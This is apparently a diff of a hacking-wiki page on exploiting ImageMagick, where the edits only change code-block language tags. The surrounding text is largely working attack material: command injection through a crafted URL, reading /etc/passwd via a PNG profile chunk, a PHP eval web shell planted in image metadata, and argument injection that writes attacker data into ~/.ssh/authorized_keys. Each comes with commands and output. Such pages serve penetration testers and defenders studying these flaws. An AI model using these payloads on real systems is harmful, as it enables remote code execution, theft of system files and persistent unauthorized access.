@@ -35,7 +35,7 @@ https://example.com"|touch "/tmp/pwned
 
 By forcing ImageMagick to request this URL, we can execute arbitrary commands:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ convert 'https://example.com"|bash -c "id > /tmp/pwned' output.png
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ convert 'https://example.com"|bash -c "id > /tmp/pwned' output.png
 </strong>$ cat /tmp/pwned
 uid=1001(user) gid=1001(user) groups=1001(user)
 </code></pre>
@@ -64,7 +64,7 @@ pop graphic-context
 
 Simply uploading and converting this file alone will now trigger the vulnerability:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ convert exploit.png output.png
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ convert exploit.png output.png
 </strong>$ cat /tmp/pwned
 uid=1001(user) gid=1001(user) groups=1001(user)
 </code></pre>
@@ -75,7 +75,7 @@ uid=1001(user) gid=1001(user) groups=1001(user)
 
 1.  **Create the file**: Take any PNG file, and add a `profile` `tEXt` chunk to it with a filename that is the file you wish to read:<br>
 
-    <pre class="language-shell-session"><code class="lang-shell-session"><strong>$ pngcrush -text a 'profile' '/etc/passwd' example.png
+    <pre class="language-shellscript"><code class="lang-shellscript"><strong>$ pngcrush -text a 'profile' '/etc/passwd' example.png
     </strong>CPU time decode 0.000000, encode 0.000000, other 0.000000, total 0.000002 sec
     <strong>$ xxd pngout.png
     </strong>00000000: 8950 4e47 0d0a 1a0a 0000 000d 4948 4452  .PNG........IHDR
@@ -88,11 +88,11 @@ uid=1001(user) gid=1001(user) groups=1001(user)
     </code></pre>
 2.  **Upload the file** to your target so ImageMagick will parse it<br>
 
-    <div data-gb-custom-block data-tag="hint" data-style="warning" class="hint hint-warning"><p>During the conversion, the following warning should appear confirming the vulnerability:</p><pre class="language-bash" data-overflow="wrap"><code class="lang-bash"><strong>keyword "Raw profile type ": bad character '0x20' @ warning/png.c/MagickPNGWarningHandler/1750.
+    <div data-gb-custom-block data-tag="hint" data-style="warning" class="hint hint-warning"><p>During the conversion, the following warning should appear confirming the vulnerability:</p><pre class="language-bash" data-overflow="wrap"><code class="lang-shellscript"><strong>keyword "Raw profile type ": bad character '0x20' @ warning/png.c/MagickPNGWarningHandler/1750.
     </strong></code></pre></div>
 3.  **Download the result** and **extract the data**: With the file downloaded, another `tEXt` or `zTXt` (compressed) chunk is added containing the content as data.<br>
 
-    <pre class="language-shell-session"><code class="lang-shell-session"><strong>$ exiftool -RawProfileType download.png | cut -d '.' -f4- | xxd -p -r
+    <pre class="language-shellscript"><code class="lang-shellscript"><strong>$ exiftool -RawProfileType download.png | cut -d '.' -f4- | xxd -p -r
     </strong>root:x:0:0:root:/root:/bin/bash
     ...
     </code></pre>
@@ -169,7 +169,7 @@ The name for these files is generated, like `/tmp/php3r1Y4p`, which _should_ be 
 
 One last caveat is the fact that the `<read>` image in the MSL file needs to be in a valid image format that ImageMagick can parse, otherwise, it won't write. This is easily circumvented however by just putting code in the metadata for the file to remain valid:
 
-<pre class="language-shell-session" data-overflow="wrap"><code class="lang-shell-session"><strong>$ convert xc:red -set 'Copyright' '&#x3C;?php @eval(@$_REQUEST["a"]); ?>' shell.png
+<pre class="language-shellscript" data-overflow="wrap"><code class="lang-shellscript"><strong>$ convert xc:red -set 'Copyright' '&#x3C;?php @eval(@$_REQUEST["a"]); ?>' shell.png
 </strong>$ cat shell.png
 ...
 IDA�c`�!�3*tEXtCopyright&#x3C;?php @eval(@$_REQUEST["a"]); ?>6�%tEXtdate:create2023-08-11T13:36:21+00:00E�%tEXtdate:modify2023-08-11T13:36:21+00:004��nIEND�B`�
@@ -220,7 +220,7 @@ When a server runs `convert` on your input, you may have control over some of it
 If you have control over the start of the file path and you can include `/` slashes in your input path, the `TEXT:` **prefix** can read the target file and show its contents in the output as text on white:
 
 ```shell-session
-$ convert TEXT:/etc/passwd output.png
+convert TEXT:/etc/passwd output.png
 ```
 
 ![](../../.gitbook/assets/output.png) = `output.png`
@@ -233,7 +233,7 @@ $ convert TEXT:/etc/passwd output.png
 
 The special [`-write [filename]`](https://imagemagick.org/script/command-line-options.php#write) argument to `convert` will write the image with its options up until the argument to a path. For this, you need to be able to inject a single option and value.&#x20;
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ convert example.png -write /tmp/test output.png
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ convert example.png -write /tmp/test output.png
 </strong><strong>$ file /tmp/test
 </strong>/tmp/test: PNG image data, 1 x 1, 8-bit colormap, non-interlaced
 </code></pre>
@@ -244,7 +244,7 @@ If this specific string is blocked, or if the `-` dash is not allowed, `+write [
 
 One **big caveat** is that the file **must be a valid image**. Otherwise, ImageMagick will refuse to write the output.&#x20;
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ convert /etc/passwd -write /tmp/test output.png
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ convert /etc/passwd -write /tmp/test output.png
 </strong>convert: no decode delegate for this image format `' @ error/constitute.c/ReadImage/738.
 convert: no images defined `output.png' @ error/convert.c/ConvertImageCommand/3325.
 <strong>$ file /tmp/test
@@ -275,7 +275,7 @@ with open("payload.bmp", "wb") as f:
 
 If we then use this file to inject arguments, ImageMagick will happily parse and write the file:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ convert payload.bmp -write ~/.ssh/authorized_keys output.png
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ convert payload.bmp -write ~/.ssh/authorized_keys output.png
 </strong><strong>$ cat ~/.ssh/authorized_keys
 </strong>BMF
 
